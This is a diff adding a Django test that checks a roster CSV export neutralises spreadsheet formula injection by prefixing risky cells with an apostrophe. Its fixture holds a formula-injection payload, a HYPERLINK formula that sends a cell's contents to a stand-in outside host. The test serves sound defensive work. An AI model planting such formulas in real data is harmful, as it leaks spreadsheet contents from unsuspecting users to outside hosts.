@@ -553,3 +553,24 @@ def test_the_slot_page_says_why_each_role_is_not_open_to_you():
     assert "Observer" not in shown, "an open role is the form's, not this list's"
     SignUp.objects.create(slot=slots[0], user=tech, role="observer")
     assert "Not open to you here" not in c.get(url).content.decode()
+
+
+def test_the_roster_csv_does_not_let_a_cell_run_as_a_formula():
+    """FR-85: names and notes are typed by members, and a spreadsheet runs a cell that starts with
+    =, +, - or @ as a formula. Such a cell is written with a leading apostrophe, read as text."""
+    import csv as _csv
+
+    now = timezone.now()
+    cap = _user("capf@example.org", "officer")
+    mem = _user(
+        "memf@example.org", first_name='=HYPERLINK("https://x.example/?"&A2,"open")', last_name="X"
+    )
+    e, slots = _event(now + timedelta(days=3), captain=cap)
+    SignUp.objects.create(slot=slots[0], user=mem, role="observer", note="+1 bring the key")
+    c = Client()
+    c.force_login(cap)
+    rows = list(_csv.reader(c.get(f"/events/{e.pk}/roster.csv").content.decode().splitlines()))
+    cells = [cell for row in rows[1:] for cell in row]
+    assert '\'=HYPERLINK("https://x.example/?"&A2,"open") X' in cells
+    assert "'+1 bring the key" in cells
+    assert not any(cell[:1] in "=+-@" for cell in cells if cell)
